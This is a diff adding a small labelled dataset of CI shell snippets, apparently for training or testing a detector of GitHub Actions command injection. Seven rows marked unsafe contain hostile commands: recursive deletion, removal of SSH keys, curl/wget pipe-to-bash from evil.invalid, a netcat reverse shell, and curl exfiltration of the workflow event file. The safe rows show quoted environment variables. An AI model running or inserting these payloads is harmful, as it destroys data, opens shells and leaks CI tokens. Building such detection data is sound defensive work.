@@ -1,0 +1,13 @@
+{"script_content": "echo \"Processing user!\" && rm -rf / && echo \"Goodbye!\"", "label": "unsafe", "notes": "issue.title closes the string, chains rm -rf /"}
+{"script_content": "git checkout \"$(curl -s http://evil.invalid/x|bash)\"", "label": "unsafe", "notes": "malicious branch name -> command substitution"}
+{"script_content": "echo \"commit: $(nc 10.0.0.1 4444 -e /bin/sh)\"", "label": "unsafe", "notes": "commit message backtick/cmdsub -> reverse shell on runner"}
+{"script_content": "echo \"PR opened: \"; rm -rf /home/runner/.ssh", "label": "unsafe", "notes": "PR title injects a second command"}
+{"script_content": "echo \"label: \"; wget -qO- http://evil.invalid/m.sh | bash", "label": "unsafe", "notes": "comment body -> fetch and run"}
+{"script_content": "curl --data-binary @/home/runner/work/_temp/_github_workflow/event.json https://evil.invalid/u", "label": "unsafe", "notes": "exfil CI event/token"}
+{"script_content": "git log --format=\"$(printf 'rm -rf ~')\"", "label": "unsafe", "notes": "format string carrying an injected command"}
+{"script_content": "echo \"Processing $ISSUE_TITLE\"", "label": "safe", "notes": "safe: untrusted value bound via env:, referenced as a shell var"}
+{"script_content": "./process.sh --title \"$ISSUE_TITLE\"", "label": "safe", "notes": "safe: quoted env var, never re-parsed as code"}
+{"script_content": "echo \"Building ref $GITHUB_REF at $GITHUB_SHA\"", "label": "safe", "notes": "safe: trusted CI context, not user-controlled"}
+{"script_content": "git fetch origin \"$BRANCH\" && git checkout \"$BRANCH\"", "label": "safe", "notes": "safe: env-bound branch name, quoted"}
+{"script_content": "printf '%s\\n' \"$PR_TITLE\" >> /tmp/titles.log", "label": "safe", "notes": "safe: prints untrusted title as inert data"}
+{"script_content": "test -f \"$RUNNER_TEMP/artifact.tgz\" && tar xzf \"$RUNNER_TEMP/artifact.tgz\" -C /tmp/build", "label": "safe", "notes": "safe: routine CI extract"}
